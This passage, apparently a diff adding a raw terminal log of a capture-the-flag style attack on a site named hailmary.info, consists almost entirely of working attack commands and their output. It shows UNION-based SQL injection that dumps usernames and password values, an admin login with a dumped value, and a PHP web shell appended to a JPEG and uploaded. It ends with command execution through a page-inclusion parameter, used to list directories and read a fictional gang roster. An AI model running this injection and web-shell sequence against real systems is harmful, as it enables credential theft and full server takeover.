+  --data-urlencode "q=' UNION SELECT database(),2#" \
+  -b cookies.txt
+[{"department":"EZE","total":"54"},{"department":"IMC","total":"42"},{"department":"SSMC","total":"75"},{"department":"SSBD","total":"110"},{"department":"ICCD","total":"23"},{"department":"hailmary","total":"2"}]
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=' UNION SELECT table_name,2 FROM information_schema.tables WHERE table_schema=database()#" \
+  -b cookies.txt
+[{"department":"EZE","total":"54"},{"department":"IMC","total":"42"},{"department":"SSMC","total":"75"},{"department":"SSBD","total":"110"},{"department":"ICCD","total":"23"},{"department":"department_stats","total":"2"},{"department":"users","total":"2"}]
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=' UNION SELECT column_name,2 FROM information_schema.columns WHERE table_name='users'#" \
+  -b cookies.txt
+[{"department":"EZE","total":"54"},{"department":"IMC","total":"42"},{"department":"SSMC","total":"75"},{"department":"SSBD","total":"110"},{"department":"ICCD","total":"23"},{"department":"id","total":"2"},{"department":"username","total":"2"},{"department":"password","total":"2"},{"department":"email","total":"2"},{"department":"is_admin","total":"2"},{"department":"dob","total":"2"},{"department":"verify","total":"2"}]
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/api/auth/get_chart" \
+  --data-urlencode "q=' UNION SELECT username,password FROM users#" \
+  -b cookies.txt
+[{"department":"EZE","total":"54"},{"department":"IMC","total":"42"},{"department":"SSMC","total":"75"},{"department":"SSBD","total":"110"},{"department":"ICCD","total":"23"},{"department":"admin","total":"a44c33fa8f1b3c29"},{"department":"casielllis","total":"e3fead76c016ff66"}]
+[winternight@WinterNight01 ~]$
+
+==================================================================
+
+=== END RECON INSIDE ===
+
+=== LOGIN AS ADMIN  ===
+
+[winternight@WinterNight01 ~]$ curl -s -X POST https://hailmary.info/api/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"admin@hailmary.com","password":"a44c33fa8f1b3c29"}' \
+  -c admin_cookies.txt
+{"message":"Login success","username":"admin","is_admin":1}
+[winternight@WinterNight01 ~]$
+
+==================================================================
+
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/backends?page=/hmvault/upload_hailmary.php" \
+  -b admin_cookies.txt
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Upload</title>
+    <style>
+        body {
+            background:#0b1727;
+            color:white;
+            font-family:Arial;
+            padding:40px;
+        }
+        .box {
+            background:#1e293b;
+            padding:20px;
+            border-radius:10px;
+            width:400px;
+        }
+        input,button {
+            margin-top:10px;
+            padding:10px;
+            width:100%;
+        }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2>Upload File</h2>
+
+
+    <form method="POST" enctype="multipart/form-data">
+        <input type="file" name="file" accept=".jpg,.jpeg,.png,.pdf">
+        <button type="submit">Upload</button>
+    </form>
+</div>
+
+</body>
+</html>
+[winternight@WinterNight01 ~]$
+
+================================================
+
+=== END OF LOGIN AS ADMIN ===
+
+=== START OF PHP WEB SHELL ===
+
+[winternight@WinterNight01 ~]$ cp image.jpeg webshell.jpeg
+[winternight@WinterNight01 ~]$ echo '<?php system($_GET["cmd"]); ?>' >> webshell.jpeg
+[winternight@WinterNight01 ~]$ file webshell.jpeg
+webshell.jpeg: JPEG image data, JFIF standard 1.01, aspect ratio, density 1x1, segment length 16, progressive, precision 8, 768x480, components 3
+[winternight@WinterNight01 ~]$ curl -s -X POST "https://hailmary.info/backends?page=/hmvault/upload_hailmary.php" \
+  -b admin_cookies.txt \
+  -F "file=@webshell.jpeg;type=image/jpeg"
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Upload</title>
+    <style>
+        body {
+            background:#0b1727;
+            color:white;
+            font-family:Arial;
+            padding:40px;
+        }
+        .box {
+            background:#1e293b;
+            padding:20px;
+            border-radius:10px;
+            width:400px;
+        }
+        input,button {
+            margin-top:10px;
+            padding:10px;
+            width:100%;
+        }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2>Upload File</h2>
+
+            <p>✅ Upload success: /hmvault/uploads/73e97394b7b1f503.jpeg</p>
+
+    <form method="POST" enctype="multipart/form-data">
+        <input type="file" name="file" accept=".jpg,.jpeg,.png,.pdf">                                                                              <button type="submit">Upload</button>
+    </form>
+</div>
+
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/backends?page=/hmvault/uploads/73e97394b7b1f503.jpeg&cmd=whoami" \
+  -b admin_cookies.txt | strings | tail -20
+q,H@sO
+ $AV
+A5!X
+8'CV
+A1mMNE
+Q:U+
+CSCS
+jr(+
+h @D
+5UjU
+(o[
+JBD]
+"Bb(
+cv'l
+ 0@P
+}LbK
+oT"^
+\V?J
+9vB$N
+www-data
+[winternight@WinterNight01 ~]$
+
+===========================================================
+
+[winternight@WinterNight01 ~]$ curl -s "https://hailmary.info/hmvault/uploads/73e97394b7b1f503.jpeg?cmd=whoami" | strings | tail -5
+}LbK
+oT"^
+\V?J
+9vB$N
+<?php system($_GET["cmd"]); ?>
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/backends" \
+  --data-urlencode "page=/hmvault/uploads/73e97394b7b1f503.jpeg" \
+  --data-urlencode "cmd= whoami | base64" \
+  -b admin_cookies.txt \
+  | strings \
+  | grep -E "^[A-Za-z0-9+/]+=*$"
+JFIF
+pSicB
+s+IF
+uIhnd
+utI4
+YqUl
+YW4q
+oTib
+gTMFui
+4nmY
+6f/n9
+XeV2
+2qBK
+EZQU
+IX/+
+QQ52
+hcFvnKB
+K1o5g+
+K95h
+pMVf
+bbbbbbc
+NcTWa
+Awij
+aq23
+balD
+ga+A8/
+SbpF
+YfVjx
+VjJ3
+GlLJ
+JD33
+3NfUo
+viS9
++n9J
+c8Un
+ffff
+TtFg
+okgG3
+33Mo
+eujUu
+is40gj
+tUUU
+k1uJ
+h5ea
+0aTUX
+/VPA
+O/B1m
+ItUQ
+n/Ji
+AQaq
+b7BZfF
+oqCzI
+YVbq
+Gvoz
+nXg/
+XEHo
+KP9lg
+nvSa
+OY97y
+LwoU
+JyRuP
+a0HB
+q4t1G
+5wkk
+FXfCx
+UUvL
+CUUU
+1AQa
+btQDP
+pqr2
+A1mMNE
+CSCS
+5UjU
+d3d3LWRhdGEK
+[winternight@WinterNight01 ~]$ echo 'd3d3LWRhdGEK' | base64 -d
+www-data
+[winternight@WinterNight01 ~]$
+
+===========================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/backends" \
+  --data-urlencode "page=/hmvault/uploads/73e97394b7b1f503.jpeg" \
+  --data-urlencode "cmd=ls / | base64" \
+  -b admin_cookies.txt | strings | grep -E "^[A-Za-z0-9+/]+=*$"
+JFIF
+pSicB
+s+IF
+uIhnd
+utI4
+YqUl
+YW4q
+oTib
+gTMFui
+4nmY
+6f/n9
+XeV2
+2qBK
+EZQU
+IX/+
+QQ52
+hcFvnKB
+K1o5g+
+K95h
+pMVf
+bbbbbbc
+NcTWa
+Awij
+aq23
+balD
+ga+A8/
+SbpF
+YfVjx
+VjJ3
+GlLJ
+JD33
+3NfUo
+viS9
++n9J
+c8Un
+ffff
+TtFg
+okgG3
+                                                                                                                                      33Mo
+eujUu
+is40gj
+tUUU
+k1uJ
+h5ea
+0aTUX
+/VPA
+O/B1m
+ItUQ
+n/Ji
+AQaq
+b7BZfF
+oqCzI
+YVbq
+Gvoz
+nXg/
+                                                                                                                                       XEHo
+KP9lg
+nvSa
+OY97y
+LwoU
+JyRuP
+a0HB
+q4t1G
+5wkk
+FXfCx
+UUvL
+CUUU
+1AQa
+btQDP
+pqr2
+A1mMNE
+CSCS
+5UjU
+YmluCmJpbi51c3ItaXMtbWVyZ2VkCmJvb3QKZGV2CmV0Ywpob21lCmxpYgpsaWIudXNyLWlzLW1l
+cmdlZApsaWI2NApsb3N0K2ZvdW5kCm1lZGlhCm1udApvcHQKcHJvYwpyb290CnJ1bgpzYmluCnNi
+aW4udXNyLWlzLW1lcmdlZApzbmFwCnNydgpzeXMKdG1wCnVzcgp2YXIK
+[winternight@WinterNight01 ~]$ echo 'YmluCmJpbi51c3ItaXMtbWVyZ2VkCmJvb3QKZGV2CmV0Ywpob21lCmxpYgpsaWIudXNyLWlzLW1l
+cmdlZApsaWI2NApsb3N0K2ZvdW5kCm1lZGlhCm1udApvcHQKcHJvYwpyb290CnJ1bgpzYmluCnNi
+aW4udXNyLWlzLW1lcmdlZApzbmFwCnNydgpzeXMKdG1wCnVzcgp2YXIK' | base64 -d
+bin
+bin.usr-is-merged
+boot
+dev
+etc
+home
+lib
+lib.usr-is-merged
+lib64
+lost+found
+media
+mnt
+opt
+proc
+root
+run
+sbin
+sbin.usr-is-merged
+snap
+srv
+sys
+tmp
+usr
+var
+[winternight@WinterNight01 ~]$
+
+=================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/backends" \
+  --data-urlencode "page=/hmvault/uploads/73e97394b7b1f503.jpeg" \
+  --data-urlencode "cmd=find / -name 'hmvault' -type d 2>/dev/null | base64" \
+  -b admin_cookies.txt | strings | grep -E "^[A-Za-z0-9+/]+=*$" | tail -5
+pqr2
+A1mMNE
+CSCS
+5UjU
+L3Zhci93d3cvaHRtbC9obXZhdWx0Cg==
+[winternight@WinterNight01 ~]$ echo 'L3Zhci93d3cvaHRtbC9obXZhdWx0Cg==' | base64 -d
+/var/www/html/hmvault
+[winternight@WinterNight01 ~]$
+
+===================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/backends" \
+  --data-urlencode "page=/hmvault/uploads/73e97394b7b1f503.jpeg" \
+  --data-urlencode "cmd=find / -name 'hmvault' -type d 2>/dev/null | base64" \
+  -b admin_cookies.txt | strings | grep -E "^[A-Za-z0-9+/]+=*$" | tail -5
+pqr2
+A1mMNE
+CSCS
+5UjU
+L3Zhci93d3cvaHRtbC9obXZhdWx0Cg==
+[winternight@WinterNight01 ~]$ echo 'L3Zhci93d3cvaHRtbC9obXZhdWx0Cg==' | base64 -d
+/var/www/html/hmvault
+[winternight@WinterNight01 ~]$ # List it
+curl -s -G "https://hailmary.info/backends" \
+  --data-urlencode "page=/hmvault/uploads/73e97394b7b1f503.jpeg" \
+  --data-urlencode "cmd=ls /var/www/html/hmvault | base64" \
+  -b admin_cookies.txt | strings | grep -E "^[A-Za-z0-9+/]+=*$" | awk 'length > 20'
+aGFpbG1hcnlfdXNlcnNsaXN0LnR4dAp1cGxvYWRfaGFpbG1hcnkucGhwCnVwbG9hZHMK
+[winternight@WinterNight01 ~]$ echo 'aGFpbG1hcnlfdXNlcnNsaXN0LnR4dAp1cGxvYWRfaGFpbG1hcnkucGhwCnVwbG9hZHMK' | base64 -d
+hailmary_userslist.txt
+upload_hailmary.php
+uploads
+[winternight@WinterNight01 ~]$
+
+====================================================
+
+[winternight@WinterNight01 ~]$ curl -s -G "https://hailmary.info/backends" \
+  --data-urlencode "page=/hmvault/uploads/73e97394b7b1f503.jpeg" \
+  --data-urlencode "cmd=cat /var/www/html/hmvault/hailmary_userslist.txt | base64" \
+  -b admin_cookies.txt | strings | grep -E "^[A-Za-z0-9+/]+=*$" | awk 'length > 20'
+WzAxXSBTYWx2YXRvcmUgUm9tYW5vCkFsaWFzIDogSWwgQ2FwbwpSb2xlIDogQ3JpbWUgQm9zcwpP
+cHMgOiBFeHRvcnRpb24gLyBJbGxlZ2FsIENhc2lub3MKU3RhdHVzIDogQUNUSVZFCgpbMDJdIE1h
+cmNvIEJlbGxpbmkKQWxpYXMgOiBUaGUgQWNjb3VudGFudApSb2xlIDogRmluYW5jaWFsIEhhbmRs
+ZXIKT3BzIDogTW9uZXkgTGF1bmRlcmluZyAvIE9mZnNob3JlIEFjY291bnRzClN0YXR1cyA6IFVO
+REVSIElOVkVTVElHQVRJT04KClswM10gTHVjYSBNb3JldHRpCkFsaWFzIDogVGhlIEJsYWRlClJv
+bGUgOiBFbmZvcmNlcgpPcHMgOiBEZWJ0IENvbGxlY3Rpb24gLyBFbGltaW5hdGlvbnMKU3RhdHVz
+IDogQVQgTEFSR0UKClswNF0gR2lvdmFubmkgUnVzc28KQWxpYXMgOiBPbGQgV29sZgpSb2xlIDog
+Q29uc2lnbGllcmUKT3BzIDogU3RyYXRlZ3kgLyBOZWdvdGlhdGlvbnMKU3RhdHVzIDogQUNUSVZF
+CgpbMDVdIEFudG9uaW8gRGVMdWNhCkFsaWFzIDogVGhlIFNtdWdnbGVyClJvbGUgOiBMb2dpc3Rp
+Y3MKT3BzIDogRHJ1ZyAmIFdlYXBvbnMgVHJhbnNwb3J0ClN0YXR1cyA6IFdBTlRFRAoKWzA2XSBD
+YXJsbyBWaXRhbGUKQWxpYXMgOiBUaGUgQmFua2VyClJvbGUgOiBGaW5hbmNpZXIKT3BzIDogU2hl
+bGwgQ29tcGFuaWVzIC8gSWxsZWdhbCBJbnZlc3RtZW50ClN0YXR1cyA6IFVOREVSIFNVUlZFSUxM
+QU5DRQoKWzA3XSBFbnpvIFJpY2NpCkFsaWFzIDogVGhlIERyaXZlcgpSb2xlIDogVHJhbnNwb3J0
+IFNwZWNpYWxpc3QKT3BzIDogR2V0YXdheSBSb3V0ZXMgLyBWZWhpY2xlcwpTdGF0dXMgOiBBQ1RJ
+VkUKClswOF0gVml0dG9yaW8gTWFuY2luaQpBbGlhcyA6IFRoZSBKdWRnZQpSb2xlIDogSW50ZXJu
+YWwgQWZmYWlycwpPcHMgOiBEaXNjaXBsaW5lIC8gSW50ZXJuYWwgSnVzdGljZQpTdGF0dXMgOiBV
+TktOT1dOCgpbMDldIEZyYW5jbyBMb21iYXJkaQpBbGlhcyA6IFRoZSBCdXRjaGVyClJvbGUgOiBI
+aXRtYW4KT3BzIDogQ29udHJhY3QgS2lsbGluZ3MKU3RhdHVzIDogQVQgTEFSR0UKClsxMF0gQWxl
+c3NpbyBDb250aQpBbGlhcyA6IFRoZSBHaG9zdApSb2xlIDogSW50ZWxsaWdlbmNlCk9wcyA6IFN1
+cnZlaWxsYW5jZSAvIEluZm9ybWFudHMKU3RhdHVzIDogQ0xBU1NJRklFRAo=
+[winternight@WinterNight01 ~]$ echo 'WzAxXSBTYWx2YXRvcmUgUm9tYW5vCkFsaWFzIDogSWwgQ2FwbwpSb2xlIDogQ3JpbWUgQm9zcwpP
+cHMgOiBFeHRvcnRpb24gLyBJbGxlZ2FsIENhc2lub3MKU3RhdHVzIDogQUNUSVZFCgpbMDJdIE1h
+cmNvIEJlbGxpbmkKQWxpYXMgOiBUaGUgQWNjb3VudGFudApSb2xlIDogRmluYW5jaWFsIEhhbmRs
+ZXIKT3BzIDogTW9uZXkgTGF1bmRlcmluZyAvIE9mZnNob3JlIEFjY291bnRzClN0YXR1cyA6IFVO
+REVSIElOVkVTVElHQVRJT04KClswM10gTHVjYSBNb3JldHRpCkFsaWFzIDogVGhlIEJsYWRlClJv
+bGUgOiBFbmZvcmNlcgpPcHMgOiBEZWJ0IENvbGxlY3Rpb24gLyBFbGltaW5hdGlvbnMKU3RhdHVz
+IDogQVQgTEFSR0UKClswNF0gR2lvdmFubmkgUnVzc28KQWxpYXMgOiBPbGQgV29sZgpSb2xlIDog
+Q29uc2lnbGllcmUKT3BzIDogU3RyYXRlZ3kgLyBOZWdvdGlhdGlvbnMKU3RhdHVzIDogQUNUSVZF
+CgpbMDVdIEFudG9uaW8gRGVMdWNhCkFsaWFzIDogVGhlIFNtdWdnbGVyClJvbGUgOiBMb2dpc3Rp
+Y3MKT3BzIDogRHJ1ZyAmIFdlYXBvbnMgVHJhbnNwb3J0ClN0YXR1cyA6IFdBTlRFRAoKWzA2XSBD
+                                                               YXJsbyBWaXRhbGUKQWxpYXMgOiBUaGUgQmFua2VyClJvbGUgOiBGaW5hbmNpZXIKT3BzIDogU2hl
+bGwgQ29tcGFuaWVzIC8gSWxsZWdhbCBJbnZlc3RtZW50ClN0YXR1cyA6IFVOREVSIFNVUlZFSUxM
+QU5DRQoKWzA3XSBFbnpvIFJpY2NpCkFsaWFzIDogVGhlIERyaXZlcgpSb2xlIDogVHJhbnNwb3J0
+IFNwZWNpYWxpc3QKT3BzIDogR2V0YXdheSBSb3V0ZXMgLyBWZWhpY2xlcwpTdGF0dXMgOiBBQ1RJ
+VkUKClswOF0gVml0dG9yaW8gTWFuY2luaQpBbGlhcyA6IFRoZSBKdWRnZQpSb2xlIDogSW50ZXJu
+YWwgQWZmYWlycwpPcHMgOiBEaXNjaXBsaW5lIC8gSW50ZXJuYWwgSnVzdGljZQpTdGF0dXMgOiBV
+TktOT1dOCgpbMDldIEZyYW5jbyBMb21iYXJkaQpBbGlhcyA6IFRoZSBCdXRjaGVyClJvbGUgOiBI
+aXRtYW4KT3BzIDogQ29udHJhY3QgS2lsbGluZ3MKU3RhdHVzIDogQVQgTEFSR0UKClsxMF0gQWxl
+c3NpbyBDb250aQpBbGlhcyA6IFRoZSBHaG9zdApSb2xlIDogSW50ZWxsaWdlbmNlCk9wcyA6IFN1
+cnZlaWxsYW5jZSAvIEluZm9ybWFudHMKU3RhdHVzIDogQ0xBU1NJRklFRAo=' | base64 -d
+[01] Salvatore Romano
+Alias : Il Capo
+Role : Crime Boss
+Ops : Extortion / Illegal Casinos
+Status : ACTIVE
+
+[02] Marco Bellini
+Alias : The Accountant
+Role : Financial Handler
+Ops : Money Laundering / Offshore Accounts
+Status : UNDER INVESTIGATION
+
+[03] Luca Moretti
+Alias : The Blade                                                                                                                          Role : Enforcer
+Ops : Debt Collection / Eliminations
+Status : AT LARGE
+
+[04] Giovanni Russo
+Alias : Old Wolf
+Role : Consigliere
+Ops : Strategy / Negotiations
+Status : ACTIVE
+
+[05] Antonio DeLuca
+Alias : The Smuggler
+Role : Logistics
+Ops : Drug & Weapons Transport
+Status : WANTED
+
+[06] Carlo Vitale
+Alias : The Banker
+Role : Financier
+Ops : Shell Companies / Illegal Investment
+Status : UNDER SURVEILLANCE
+
+[07] Enzo Ricci
+Alias : The Driver
+Role : Transport Specialist
+Ops : Getaway Routes / Vehicles
+Status : ACTIVE
+
+[08] Vittorio Mancini
+Alias : The Judge
+Role : Internal Affairs
+Ops : Discipline / Internal Justice
+Status : UNKNOWN
+
+[09] Franco Lombardi
+Alias : The Butcher
+Role : Hitman
+Ops : Contract Killings
+Status : AT LARGE
+
+[10] Alessio Conti
+Alias : The Ghost
+Role : Intelligence
+Ops : Surveillance / Informants
+Status : CLASSIFIED
+[winternight@WinterNight01 ~]$
+
+=== END OF PHP WEB SHELL ===
